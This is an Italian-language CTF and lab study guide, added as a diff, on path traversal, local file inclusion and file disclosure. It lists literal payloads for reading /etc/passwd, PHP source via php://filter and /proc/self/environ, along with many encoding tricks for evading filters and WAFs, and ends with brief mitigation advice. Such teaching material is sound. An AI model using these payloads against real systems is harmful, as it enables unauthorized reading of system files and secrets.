@@ -1,0 +1,193 @@
+================================================================================
+PATH TRAVERSAL / LFI / FILE DISCLOSURE — GUIDA APPROFONDITA (CTF / LAB)
+Riferimento: WS_1.2 - File Disclosure and SSRF (materiale web del corso)
+================================================================================
+Usa solo su target autorizzati (challenge, laboratorio, tue macchine).
+================================================================================
+
+--------------------------------------------------------------------------------
+1) MODELLI MENTALI: COME NASCE LA VULNERABILITÀ
+--------------------------------------------------------------------------------
+
+A) Concatenazione naive
+   Il server costruisce un path così (pseudo-codice):
+     path = CARTELLA_BASE + input_utente
+   Se BASE è "/var/www/html/docs/" e tu passi "../../../etc/passwd", il risultato
+   può risalire fuori dalla cartella prevista SE il parser non normalizza bene.
+
+B) Include / readfile
+   In PHP tipico: include($_GET['page'].".php");
+   Qui non basta il traversal: spesso devi:
+   - chiudere la logica con null byte (storico) oppure
+   - usare wrapper (php://filter) oppure
+   - sfruttare che l'estensione .php viene aggiunta in modo bypassabile.
+
+C) Normalizzazione parziale
+   Molte challenge applicano un filtro "ingenuo" (regex, replace una volta sola).
+   La chiave è capire: cosa viene rimosso, in che ordine, e con quale encoding
+   (query string vs path vs JSON).
+
+
+--------------------------------------------------------------------------------
+2) PAYLOAD DI BASE (LINUX) — ESEMPI LETTERALI
+--------------------------------------------------------------------------------
+
+  ../../../etc/passwd
+  ....//....//....//etc/passwd
+  /var/www/../../etc/passwd
+  ..//..//..//etc/passwd
+
+Perché "....//" ?
+  Se il filtro fa replace("../", "") una sola volta:
+    "....//"  ->  dopo rimozione del primo "../" interno diventa "../"
+  Se il filtro è ripetuto fino a stabilità, serve un'altra strategia (vedi §4).
+
+
+--------------------------------------------------------------------------------
+3) LFI CON ESTENSIONE FORZATA (es. aggiunge ".php")
+--------------------------------------------------------------------------------
+
+Esempio vulnerabile:
+  include("pages/" . $_GET['f'] . ".php");
+
+Obiettivi tipici CTF:
+  - Leggere sorgente PHP (senza eseguirlo): wrapper filter in base64.
+  - Leggere /flag o file fuori da pages/.
+
+Wrapper (PHP) — lettura sorgente come stringa base64 (utile per bypass parser):
+  php://filter/convert.base64-encode/resource=pages/index
+  (il .php può essere aggiunto dopo: verifica comportamento reale)
+
+Esempi da provare (adatta ai nomi file della challenge):
+  php://filter/read=convert.base64-encode/resource=flag
+  php://filter/convert.base64-encode/resource=../../../../etc/passwd
+
+Nota: alcuni filtri bloccano "php://" o "://" — prova varianti di encoding o
+concatenazioni se la challenge lo permette (raro ma possibile in CTF creativi).
+
+
+--------------------------------------------------------------------------------
+4) ELUSIONE DEI PRINCIPALI BLOCCHI (FILTRI) — TECNICHE DA CTF
+--------------------------------------------------------------------------------
+
+--- 4.1 Blocco della sottostringa "../" (replace singolo o globale debole) ---
+
+  a) Doppio slash dopo i punti:
+       ....//....//etc/passwd
+     Spesso rompe regex che cercano esattamente "../".
+
+  b) URL-encoding dello slash:
+       ..%2f..%2f..%2fetc%2fpasswd
+     Se il filtro opera sul path decodificato una volta ma l'input arriva encoded.
+
+  c) Doppia URL-encoding (bypass di WAF/proxy che decodifica una volta):
+       ..%252f..%252f..%252fetc%252fpasswd
+     (%25 = '%', quindi %252f diventa %2f dopo una decode, poi "/" dopo la seconda)
+
+  d) Punto codificato:
+       %2e%2e%2f%2e%2e%2f  (= "../" dopo decode)
+
+  e) Backslash su ambienti misti (Windows / PHP storici):
+       ..\..\..\windows\win.ini
+
+  f) Path assoluto se il codice concatena senza forzare la cwd:
+       Se l'app fa open(BASE + user) ma BASE non ha trailing slash fisso,
+       a volte passare "/etc/passwd" o "////etc/passwd" produce path assoluti
+       (dipende dal linguaggio: in molti OS un path che inizia con "/" ignora il prefisso).
+
+
+--- 4.2 Blocco di ".." (due punti letterali) ---
+
+  a) Codifica solo i punti:
+       %2e%2e/
+
+  b) Unicode / sequenze storiche (IIS vecchi, parser legacy — prova solo se la
+     challenge "sa" di vecchie vulnerabilità):
+       %c0%ae%c0%ae/   (varianti — dipende dal server)
+
+  c) Tab/newline se il filtro è naive e splitta su caratteri:
+       .%09./.%09.   (raro ma compare in CTF)
+
+
+--- 4.3 Blocco parole chiave: "etc", "passwd", "flag" ---
+
+  a) Case folding (Windows, o MySQL-style case-insensitive filesystem):
+       /EtC/PaSsWd
+
+  b) Nested paths inutili ma validi:
+       /etc/./passwd
+       /etc/passwd/
+
+  c) Symlink mentali: in CTF a volte il flag non è /flag ma in /app/secret.txt
+     — enumera con errori, LFI su config, .env.
+
+  d) Doppio encoding delle lettere della parola vietata (come §4.1c).
+
+
+--- 4.4 Blocco "http", "php", "filter", "data" ---
+
+  Spesso in LFI/SSRF ibridi. Tecniche:
+  - Mixed case: pHp://
+  - Tab/newline nei parser mal fatti: p%09hp://
+  - Wrapping in redirect controllato (altro parametro)
+
+
+--- 4.5 Null byte %00 (PHP storico, lunghezza fissa) ---
+
+  Storicamente: file.php%00 per troncare suffissi aggiunti dal codice.
+  Sulle versioni moderne di PHP è quasi sempre INUTILE — tienilo come carta
+  da giocare solo se la challenge annuncia stack vecchio o comportamento anomalo.
+
+
+--- 4.6 Log rotatation / proc (Linux) — idee da CTF avanzati ---
+
+  A volte non serve traversal: basta sapere path fissi:
+    /proc/self/environ
+    /proc/self/cmdline
+    /proc/self/cwd/...
+  Utile quando "flag" è in variabile d'ambiente o cwd noto.
+
+
+--------------------------------------------------------------------------------
+5) FILE DISCLOSURE SENZA TRAVERSAL
+--------------------------------------------------------------------------------
+
+  - File di backup: index.php.bak, index.php~, .swp, .swo
+  - Directory listing acceso
+  - Repository .git esposto (usa digger/strumenti dedicati se consentito)
+  - ID incrementali su download: ?id=1 → prova 2,3, path traversal sull'id se
+    il backend mappa ID→path in modo debole
+
+
+--------------------------------------------------------------------------------
+6) WORKFLOW CONSIGLIATO IN GARA (ORDINE DI PROVA)
+--------------------------------------------------------------------------------
+
+  1) Identifica parametro sospetto (file, page, path, doc, include, template).
+  2) Prova lettura innocua: ../../../../etc/passwd e varianti §4.1.
+  3) Se errori PHP/Java/Python: leggi stack trace → path reali sul server.
+  4) Se include con estensione: php://filter base64 su file vicini noti.
+  5) Se filtri aggressivi: enumera cosa è vietato (fuzz leggero) e passa a
+     doppia encoding / %2e / nested ./
+
+
+--------------------------------------------------------------------------------
+7) SSRF IN BREVE (stesso modulo WS_1.2)
+--------------------------------------------------------------------------------
+
+  Se il path non basta ma c'è fetch di URL, collega alla guida ssrf_guida.txt
+  nella stessa cartella web/.
+
+
+--------------------------------------------------------------------------------
+8) MITIGAZIONE (PER CAPITOLO DIFESA)
+--------------------------------------------------------------------------------
+
+  - Allowlist di path (basename consentiti), mai blacklist fragile
+  - realpath() + verifica prefisso directory consentita
+  - Separazione netta tra "nome pagina" e filesystem (mappa ID→file interno)
+
+
+================================================================================
+FINE GUIDA
+================================================================================
